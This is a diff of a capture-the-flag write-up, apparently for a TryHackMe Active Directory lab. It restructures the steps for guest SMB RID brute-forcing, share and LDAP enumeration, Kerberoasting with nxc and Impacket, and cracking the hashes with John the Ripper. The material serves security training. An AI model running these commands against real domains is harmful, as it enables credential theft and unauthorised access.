@@ -64,43 +64,44 @@ PORT     STATE SERVICE           REASON          VERSION
 ```
 
 
-
-
 * **Findings:** The domain name is `thm.local`, and the Domain Controller is `ad.thm.local`.
-* Using anonymous LDAP bind and SMB Guest access, enumerate and compile a list of valid domain users (`users.txt`).
-
+* Enumerate valid domain users (`users.txt`) via SMB RID brute-forcing using Guest access:
 ```bash
 nxc smb 10.49.130.208 -u 'guest' -p '' --rid-brute
 ```
+
+* Add the target IP and domain names to `/etc/hosts` (`10.49.130.208 thm.local ad.thm.local`):
 ```bash
 nano /etc/hosts
 cat /etc/hosts
-(10.49.130.208 ad.thm.local thm.local)
-```
-```bash
-nxc smb ad.thm.local -u 'guest' -p '' --shares
-```
-```bash
-nxc ldap ad.thm.local -u 'guest' -p ''
 ```
 
+* Enumerate accessible SMB shares and verify anonymous/Guest LDAP binding:
+```bash
+nxc smb ad.thm.local -u 'guest' -p '' --shares
+nxc ldap ad.thm.local -u 'guest' -p ''
+```
 
 ---
 
 ### 2. Initial Access (Kerberoasting & Password Spraying)
-Perform **Kerberoasting** using the Guest account to request Service Principal Name (SPN) tickets and extract hashes.
-
+Perform **Kerberoasting** using the Guest account to request Service Principal Name (SPN) tickets and extract hashes:
 ```bash
 nxc ldap ad.thm.local -u 'guest' -p '' --kerberoasting kerberoastables.txt
 ```
-or
+*(Alternative using Impacket)*:
 ```bash
 GetUserSPNs.py thm.local/guest -no-pass -dc-ip 10.49.130.208 -request -outputfile kerberoast.hashes
 ```
+
+Crack the retrieved hash using `John the Ripper` with the `rockyou.txt` wordlist to recover the user credentials:
 ```bash
 john kerberoastables.txt --wordlist=/usr/share/wordlists/rockyou.txt
-john --show kerberoastables.txt 
+john --show kerberoastables.txt
 ```
+
+
+
 
 
 * Crack the retrieved hash using `John the Ripper` or `Hashcat` to recover the credentials for `CODY_ROY`:
